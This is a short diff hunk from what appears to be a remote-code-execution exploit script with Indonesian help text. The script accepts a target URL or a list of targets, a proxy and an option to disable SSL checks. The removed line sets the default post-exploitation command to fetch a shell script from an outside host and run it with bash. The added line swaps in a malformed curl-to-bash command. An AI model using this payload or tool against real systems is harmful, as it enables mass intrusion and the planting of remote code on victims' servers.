@@ -274,7 +274,7 @@ def main():
     parser.add_argument("-t", "--target", help="Target URL (contoh: http://example.com)")
     parser.add_argument("-l", "--list", help="File berisi daftar target (satu per baris)")
     parser.add_argument("--sku", help="Gunakan SKU tertentu (abaikan deteksi otomatis)")
-    parser.add_argument("--cmd", default="bash -c \"$(curl -fsSLk cybersechaxor.net/group.sh)\"",
+    parser.add_argument("--cmd", default="bash -c \"$(curl -fsSLk id)\"",
                         help="Perintah yang akan dijalankan jika RCE berhasil")
     parser.add_argument("--proxy", help="Proxy (contoh: http://127.0.0.1:8080)")
     parser.add_argument("--no-verify", action="store_true", help="Nonaktifkan verifikasi SSL")
